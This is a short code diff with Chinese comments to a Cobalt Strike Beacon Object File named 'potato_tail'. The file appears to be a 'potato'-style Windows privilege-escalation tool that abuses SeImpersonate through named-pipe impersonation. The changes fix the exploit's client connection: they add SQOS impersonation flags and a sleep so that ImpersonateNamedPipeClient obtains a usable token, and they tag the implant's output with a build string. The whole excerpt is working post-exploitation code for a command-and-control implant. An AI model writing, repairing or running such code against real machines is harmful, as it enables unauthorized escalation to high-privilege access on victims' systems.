@@ -320,11 +320,18 @@ static BOOL TriggerSeImpersonate(int mode)
 static DWORD WINAPI SelfTestThread(LPVOID param)
 {
     KERNEL32$Sleep(150);
+    /* mode 0 走的就是这个线程（go() 里 CreateThread(SelfTestThread)），不是
+       TriggerSeImpersonate(0)；两处都得带 SQOS，否则 CreateFile 默认
+       SecurityAnonymous → 服务端 ImpersonateNamedPipeClient 拿 1368。 */
     HANDLE h = KERNEL32$CreateFileA(g_pipeName, GENERIC_READ | GENERIC_WRITE, 0, NULL,
-                                    OPEN_EXISTING, 0, NULL);
+                                    OPEN_EXISTING,
+                                    SECURITY_SQOS_PRESENT | SECURITY_IMPERSONATION, NULL);
     if (h != INVALID_HANDLE_VALUE) {
         DWORD w = 0;
         KERNEL32$WriteFile(h, "x", 1, &w, NULL);
+        /* 等对端（服务端）模拟完并关闭，再断开；立刻 Close 会让
+           ImpersonateNamedPipeClient 拿不到有效客户端信息 */
+        KERNEL32$Sleep(500);
         KERNEL32$CloseHandle(h);
     }
     return 0;
@@ -340,7 +347,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d\n", mode, BeaconIsAdmin());
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "1959489+sqos");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
